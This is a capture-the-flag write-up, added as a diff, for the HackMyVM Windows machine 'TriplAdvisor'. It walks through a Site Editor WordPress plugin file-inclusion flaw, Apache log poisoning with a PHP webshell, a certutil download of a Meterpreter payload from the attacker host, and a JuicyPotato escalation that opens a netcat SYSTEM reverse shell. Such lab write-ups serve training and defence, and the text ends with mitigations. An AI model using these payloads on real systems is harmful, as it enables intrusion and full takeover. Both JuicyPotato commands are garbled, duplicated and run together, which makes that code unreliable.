@@ -1,0 +1,478 @@
+---
+title: "TriplAdvisor"
+description: "HackMyVM Windows machine exploited through a WordPress plugin's Local File Inclusion, chained into log poisoning for RCE, then JuicyPotato for SYSTEM."
+pubDate: "2026-12-10"
+heroImage: "../../../assets/images/hackmyvm/tripladvisor.png"
+platform: "hackmyvm"
+difficulty: "easy"
+os: "windows"
+---
+
+## Overview
+
+TriplAdvisor is a beginner-friendly Windows machine from HackMyVM, themed as a travel-review website. The path runs from a vulnerable WordPress plugin to a full SYSTEM shell, with no credentials needed anywhere along the way.
+
+|                |                             |
+| -------------- | --------------------------- |
+| **Platform**   | HackMyVM                    |
+| **OS**         | Windows                     |
+| **Difficulty** | Easy                        |
+| **Target**     | `10.0.2.7` (my lab network) |
+
+**Attack path**
+
+1. Discover the host and scan it. SMB, WinRM, and an Apache server fronting a WordPress site.
+2. Identify the CMS, its theme, and a plugin called `editor`. The plugin's own readme reveals its real name and version.
+3. That version is vulnerable to a known Local File Inclusion (CVE-2018-7422). Confirm it by reading a harmless Windows file.
+4. Fuzz for other readable files and find the Apache logs. Poison the access log with PHP code in the User-Agent header, then include that same log through the LFI to get code execution.
+5. Use the code execution to pull down and run a reverse shell payload. Initial access as the `websvc` service account.
+6. That account holds `SeImpersonatePrivilege`. JuicyPotato abuses it to get a SYSTEM-level command, which is used to spawn a SYSTEM shell.
+
+## Reconnaissance
+
+### Finding the target
+
+As always, a ping sweep of the lab network finds the host:
+
+```bash
+fping -ag 10.0.2.0/24 2> /dev/null
+```
+
+```text
+10.0.2.7
+```
+
+### Port scan
+
+This time the scan goes straight to every port with version detection and default scripts, rather than the usual top-1000-only pass:
+
+```bash
+nmap -sC -sV -T4 -p- 10.0.2.7
+```
+
+```text
+PORT     STATE SERVICE      VERSION
+445/tcp  open  microsoft-ds?
+5985/tcp open  http         Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)
+|_http-server-header: Microsoft-HTTPAPI/2.0
+|_http-title: Not Found
+8080/tcp open  http         Apache httpd
+|_http-server-header: Apache
+|_http-open-proxy: Proxy might be redirecting requests
+|_http-title: Did not follow redirect to http://tripladvisor:8080/wordpress/
+Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+```
+
+Three things stand out:
+
+- **445/tcp:** SMB.
+- **5985/tcp:** WinRM, Microsoft's remote-management service.
+- **8080/tcp:** Apache, redirecting to a hostname (`tripladvisor`) instead of an IP.
+
+Nmap already fingerprints the OS as Windows from the SMB response, and the `smb2-time`/`smb2-security-mode` script output (clock skew, message signing not required) confirms it further. Since Apache redirects to a hostname the DNS does not know about, that hostname has to be mapped manually before anything on port 8080 will load correctly:
+
+```bash
+sudo nano /etc/hosts
+```
+
+```text
+10.0.2.7 tripladvisor
+```
+
+## Web Enumeration
+
+### Identifying the CMS
+
+With the hostname resolving, WhatWeb gives a quick fingerprint of the site:
+
+```bash
+whatweb http://tripladvisor:8080/wordpress/
+```
+
+With the hostname in place, WhatWeb identifies the technologies behind the page:
+
+```text
+http://tripladvisor:8080/wordpress/ [200 OK]
+Apache, Bootstrap[5.1.19], Cookies[PHPSESSID], Country[RESERVED][ZZ],
+HTML5, HTTPServer[Apache], HttpOnly[PHPSESSID], JQuery[1.12.4],
+PoweredBy[WordPress], Script[text/javascript], WordPress,
+x-pingback[http://tripladvisor:8080/wordpress/xmlrpc.php]
+```
+
+The site is running WordPress, so the next step is to enumerate the CMS and its components. CMSeeK does that for us:
+
+```bash
+cmseek -u http://tripladvisor:8080/wordpress/
+```
+
+The relevant part of the output is:
+
+```text
+CMS: WordPress
+
+Plugins Enumerated: 1
+Plugin: editor
+URL: http://tripladvisor:8080/wordpress/wp-content/plugins/editor
+
+Themes Enumerated: 1
+Theme: expert-adventure-guide
+Version: 5.1.19
+
+Usernames harvested: 1
+admin
+```
+
+There is only one plugin, named `editor`. Before looking for an exploit, it is worth checking the plugin's own readme. These files often disclose the actual version and can help avoid relying on an inaccurate fingerprint from an automated tool:
+
+```bash
+curl http://tripladvisor:8080/wordpress/wp-content/plugins/editor/readme.txt
+```
+
+The readme identifies the plugin as **Site Editor** and reports a stable tag of `1.1`. This is important: CMSeeK's output should not be treated as the authoritative plugin version. The version stated in the plugin's readme is the one to use when searching for known vulnerabilities.
+
+### Finding a vulnerable plugin
+
+SearchSploit can search the local Exploit-DB database for public exploits affecting WordPress plugins:
+
+```bash
+searchsploit wordpress editor
+```
+
+Among the results is a Local File Inclusion vulnerability affecting Site Editor 1.1.1:
+
+```text
+WordPress Plugin Site Editor 1.1.1 - Local File Inclusion
+EDB-ID: 44340
+CVE: CVE-2018-7422
+```
+
+We can copy the exploit entry locally and inspect its details:
+
+```bash
+searchsploit -m 44340
+cat 44340.txt
+```
+
+The description explains that the vulnerable file is:
+
+```text
+editor/extensions/pagebuilder/includes/ajax_shortcode_pattern.php
+```
+
+The `ajax_path` request parameter is passed to PHP's `require_once()` without proper sanitisation. This allows a remote user to make the application include a file from the local filesystem. The proof of concept in the advisory uses `/etc/passwd`, which is appropriate for a Linux target; here we need to adapt the test to Windows.
+
+## Initial Access
+
+### Confirming the Local File Inclusion
+
+The vulnerable endpoint is reachable under the plugin's directory. We first try to include a harmless Windows file, `win.ini`:
+
+```bash
+curl -s 'http://tripladvisor:8080/wordpress/wp-content/plugins/editor/editor/extensions/pagebuilder/includes/ajax_shortcode_pattern.php?ajax_path=/windows/win.ini'
+```
+
+The response contains the contents of the file:
+
+```text
+; for 16-bit app support
+[fonts]
+[extensions]
+[mci extensions]
+[files]
+[Mail]
+MAPI=1
+{"success":true,"data":{"output":[]}}
+```
+
+That confirms the Local File Inclusion works. Since the target is Windows, the next task is to discover which useful files we can read. In particular, Apache's log files may let us turn this file inclusion into code execution.
+
+### Finding the Apache logs
+
+Instead of guessing paths manually, we can fuzz the `ajax_path` parameter with a wordlist containing common Windows file paths. Wfuzz's `--hh 72` option filters out responses with 72 characters, which removes the uninteresting default response:
+
+```bash
+wfuzz -c -w /usr/share/seclists/Fuzzing/LFI/LFI-gracefulsecurity-windows.txt \
+  -u "http://tripladvisor:8080/wordpress/wp-content/plugins/editor/editor/extensions/pagebuilder/includes/ajax_shortcode_pattern.php?ajax_path=FUZZ" \
+  --hh 72 2>/dev/null
+```
+
+A few results stand out:
+
+```text
+200  7 L       13 W        129 Ch  C:/Windows/win.ini
+200  21 L      135 W       861 Ch  C:/WINDOWS/System32/drivers/etc/hosts
+200  5852 L    71144 W     1655512 Ch  C:/xampp/apache/logs/access.log
+200  33730 L   711869 W    5741924 Ch  C:/xampp/apache/logs/error.log
+```
+
+Both Apache logs are readable. The access log is particularly interesting because it records information supplied by the client, including the User-Agent header. If we can make Apache write PHP code into that log and then include the log through the LFI, PHP may interpret the injected code.
+
+We can confirm that the access log is being read by requesting it directly through the vulnerable endpoint and limiting the output:
+
+```bash
+curl -s 'http://tripladvisor:8080/wordpress//wp-content/plugins/editor/editor/extensions/pagebuilder/includes/ajax_shortcode_pattern.php?ajax_path=/xampp/apache/logs/access.log' | head -n 10
+```
+
+The output contains the HTTP requests made so far, including their User-Agent values. That gives us the log-poisoning route.
+
+### Poisoning the access log
+
+The idea is to send a request whose User-Agent header contains PHP code. Apache stores that header in `access.log`. Later, when PHP includes the log file through the LFI, the injected PHP is evaluated.
+
+We send a PHP snippet that executes the command supplied in the `cmd` query parameter:
+
+```bash
+curl -A "<?php system(\$_GET['cmd']);?>" http://tripladvisor:8080/wordpress/
+```
+
+The request itself does not need to return anything interesting. Its purpose is to get the PHP snippet written into the access log. We can then include that log and supply a command:
+
+```bash
+curl "http://tripladvisor:8080/wordpress/wp-content/plugins/editor/editor/extensions/pagebuilder/includes/ajax_shortcode_pattern.php?ajax_path=C:\xampp\apache\logs\access.log&cmd=dir"
+```
+
+The response now contains the output of `dir`, showing the contents of the vulnerable plugin's `includes` directory. This confirms that the log is being interpreted as PHP and that we have achieved remote command execution.
+
+### Getting a reverse shell
+
+Running commands through the HTTP request is useful, but an interactive shell will make the rest of the machine much easier to explore. I generate a Windows x64 Meterpreter reverse TCP executable and start a matching handler in Metasploit:
+
+```bash
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=eth0 LPORT=4444 -f exe -o shell.exe
+```
+
+```bash
+msfconsole -q -x "use exploit/multi/handler; set PAYLOAD windows/x64/meterpreter/reverse_tcp; set LHOST eth0; set LPORT 4444; run"
+```
+
+The handler listens on port `4444`. In another terminal, I serve the directory containing `shell.exe` over HTTP:
+
+```bash
+python3 -m http.server 80
+```
+
+Using the command execution through the poisoned log, I make the target download the executable with `certutil`:
+
+```bash
+curl "http://tripladvisor:8080/wordpress/wp-content/plugins/editor//editor/extensions/pagebuilder/includes/ajax_shortcode_pattern.php?ajax_path=C:\xampp\apache\logs\access.log&cmd=certutil+-urlcache+-split+-f+http://10.0.2.6/shell.exe+C:\Windows\Temp\shell.exe"
+```
+
+The output confirms that the download completed successfully. Next, I execute the payload through the same command-execution primitive:
+
+```bash
+curl -s "http://tripladvisor:8080/wordpress/wp-content/plugins/editor//editor/extensions/pagebuilder/includes/ajax_shortcode_pattern.php?ajax_path=C:\xampp\apache\logs\access.log&cmd=C:\Windows\Temp\shell.exe"
+```
+
+Back in Metasploit, the handler receives the connection and opens a Meterpreter session:
+
+```text
+[*] Sending stage (248902 bytes) to 10.0.2.7
+[*] Meterpreter session 1 opened (10.0.2.6:4444 -> 10.0.2.7:49316)
+```
+
+We have our initial foothold on the machine. The next step is to identify the account and check which privileges it has.
+
+## Privilege Escalation
+
+### Enumerating the account
+
+From Meterpreter, `getuid` shows that the session belongs to the `websvc` service account:
+
+```text
+meterpreter > getuid
+Server username: TRIPLADVISOR\websvc
+```
+
+The system information identifies the target as a 64-bit Windows Server 2008 R2 machine:
+
+```text
+meterpreter > sysinfo
+
+Computer        : TRIPLADVISOR
+OS              : Windows Server 2008 R2 (6.1 Build 7600).
+Architecture    : x64
+System Language : en_US
+Domain          : WORKGROUP
+Logged On Users : 1
+Meterpreter     : x64/windows
+```
+
+We should also check the privileges assigned to this account:
+
+```text
+meterpreter > getprivs
+
+Enabled Process Privileges
+==========================
+
+Name
+----
+SeChangeNotifyPrivilege
+SeCreateGlobalPrivilege
+SeImpersonatePrivilege
+SeIncreaseWorkingSetPrivilege
+```
+
+The important one is `SeImpersonatePrivilege`. On this version of Windows, it can be abused with JuicyPotato to impersonate a privileged token and execute a process as `NT AUTHORITY\SYSTEM`.
+
+I first try Meterpreter's built-in `getsystem` command, but it does not succeed:
+
+```text
+meterpreter > getsystem
+[-] priv_elevate_getsystem: Operation failed: 1726
+```
+
+The module tries several named-pipe and token-impersonation techniques, including EFSRPC, but none of them work in this case. Since the account does have `SeImpersonatePrivilege`, we can try JuicyPotato instead.
+
+### Abusing SeImpersonatePrivilege with JuicyPotato
+
+I use [JuicyPotato](https://github.com/ohpe/juicy-potato) for the token impersonation and a Netcat executable to obtain a separate reverse shell. Both binaries are uploaded to a directory writable by the current user:
+
+```text
+meterpreter > upload JuicyPotato.exe c:\\users\\public\\downloads\\JuicyPotato.exe
+meterpreter > upload nc.exe c:\\users\\public\\downloads\\nc.exe
+```
+
+I start a Netcat listener on my attacking machine:
+
+```bash
+nc -lvp 1234
+```
+
+Then I open a regular Windows command shell from Meterpreter and move to the directory where the tools were uploaded:
+
+```text
+meterpreter > shell
+cd c:\Users\Public\Downloads
+dir
+```
+
+Before trying to spawn a shell, it is useful to verify that the potato exploit can actually create a process as SYSTEM. The test command runs `whoami`:
+
+```bash
+JuicyPotato.exe -l 1337 -p c:\windows\system32\cmd.exe -a "/c whoami" -t * JuicyPotato.exe -l 1337 -p c:\windows\system32\cmd.exe -a "/c whoami" -t *JuicyPotato2.exe -l 1337 -p c:\windows\system32\cmd.exe -a "/c whoami" -t *
+```
+
+The output confirms that the process is running as `NT AUTHORITY\SYSTEM`:
+
+```text
+[+] authresult 0
+{4991d34b-80a1-4291-83b6-3328366b9097};NT AUTHORITY\SYSTEM
+
+[+] CreateProcessWithTokenW OK
+```
+
+With that confirmed, I use JuicyPotato to launch Netcat and connect back to my listener, passing it `cmd.exe`:
+
+```bash
+JuicyPotato.exe -l 1337 -p c:\windows\system32\cmd.exe -a "/c c:\users\public\downloads\nc.exe 10.0.2.6 1234 -e cmd.exe" -t * JuicyPotato.exe -l 1337 -p c:\windows\system32\cmd.exe -a "/c c:\users\public\downloads\nc.exe 10.0.2.6 1234 -e cmd.exe" -t *
+```
+
+The listener on my attacking machine receives the connection. We now have a command prompt running as SYSTEM:
+
+```text
+connect to [10.0.2.6] from tripladvisor [10.0.2.7] 49174
+Microsoft Windows [Version 6.1.7600]
+
+C:\Windows\system32>
+```
+
+### Finding the flags
+
+Now that we have a command prompt running as `NT AUTHORITY\SYSTEM`, we can start looking for the flags. Since we have SYSTEM privileges, we can access the different user profiles on the machine.
+
+The first thing I do is navigate to `C:\Users` and list its contents to see which user profiles exist:
+
+```cmd
+cd C:\Users
+dir
+```
+
+The output shows three directories:
+
+```text
+ Directory of C:\Users
+
+06/29/2024  12:26 PM    <DIR>          .
+06/29/2024  12:26 PM    <DIR>          ..
+06/29/2024  07:09 PM    <DIR>          Administrator
+07/13/2009  08:52 PM    <DIR>          Public
+06/29/2024  07:11 PM    <DIR>          websvc
+               0 File(s)              0 bytes
+               5 Dir(s)  23,846,887,424 bytes free
+```
+
+We can see the `Administrator` and `websvc` profiles, in addition to the default `Public` directory. Since our initial foothold was obtained as `websvc`, I start by checking that user's profile.
+
+I move into `websvc` and list its contents:
+
+```cmd
+cd websvc
+dir
+```
+
+The profile contains the usual Windows user directories, including `Desktop`. Since CTF user flags are commonly placed on the user's desktop, I list that directory:
+
+```cmd
+dir Desktop
+```
+
+The output reveals the `user.txt` file:
+
+```text
+ Directory of C:\Users\websvc\Desktop
+
+08/15/2024  08:02 PM    <DIR>          .
+08/15/2024  08:02 PM    <DIR>          ..
+06/30/2024  09:10 AM                33 user.txt
+               1 File(s)             33 bytes
+               2 Dir(s)  23,846,887,424 bytes free
+```
+
+This is the user flag. We have therefore found the first flag under the desktop of the `websvc` account.
+
+Now that we have the user flag, we can move on to the other profile we found earlier: `Administrator`. Because our current shell is running as SYSTEM, we have enough privileges to access its files as well.
+
+I go back to `C:\Users`, enter the `Administrator` directory and list its contents:
+
+```cmd
+cd C:\Users
+cd Administrator
+dir
+```
+
+The directory listing shows the Administrator profile and its usual folders. As before, I check the desktop:
+
+```cmd
+dir Desktop
+```
+
+This time, the listing contains `root.txt`:
+
+```text
+ Directory of C:\Users\Administrator\Desktop
+
+08/15/2024  08:02 PM    <DIR>          .
+08/15/2024  08:02 PM    <DIR>          ..
+06/30/2024  09:10 AM                33 root.txt
+               1 File(s)             33 bytes
+               2 Dir(s)  23,846,887,424 bytes free
+```
+
+And that's it! We have located both flags: `user.txt` in `C:\Users\websvc\Desktop` and `root.txt` in `C:\Users\Administrator\Desktop`. Their contents are intentionally omitted from this write-up.
+
+## Mitigations
+
+- **Keep WordPress and its plugins up to date.** The initial foothold depended on a Local File Inclusion vulnerability in the Site Editor plugin. Remove unused plugins and verify the installed version of every component.
+- **Validate file paths before including them.** User-controlled input must never be passed directly to `require_once()`. If a feature needs to load files, use a strict allowlist and canonicalise paths before accessing them.
+- **Protect application logs.** Logs should not be stored where the web application can execute them as PHP. User-controlled headers must be treated as data, not executable code.
+- **Limit the web service account's privileges.** The `websvc` account had `SeImpersonatePrivilege`, which made the final escalation possible. Service accounts should receive only the rights they actually need.
+- **Restrict outbound network access and executable downloads.** This would make it harder for an attacker who has command execution to download and launch a payload.
+
+## Lessons learned
+
+- **Check the real version of a plugin.** Automated enumeration is useful, but it can report misleading version information. Reading the plugin's own `readme.txt` gave us the version needed to identify the vulnerability.
+- **Adapt exploits to the target operating system.** The public proof of concept for CVE-2018-7422 uses a Linux path. On this Windows host, testing with `C:\Windows\win.ini` confirmed the same LFI.
+- **Think about what gets written to logs.** The access log was readable through the LFI, and it also stored the User-Agent header we controlled. Combining those two facts turned file disclosure into command execution.
+- **A failed built-in escalation does not end the search.** Meterpreter's `getsystem` failed, but checking the account's privileges revealed `SeImpersonatePrivilege`, which pointed to another technique.
+- **Verify privilege escalation before opening a shell.** Running `whoami` through JuicyPotato confirmed that the spawned process really had SYSTEM privileges before using it to establish the final reverse shell.
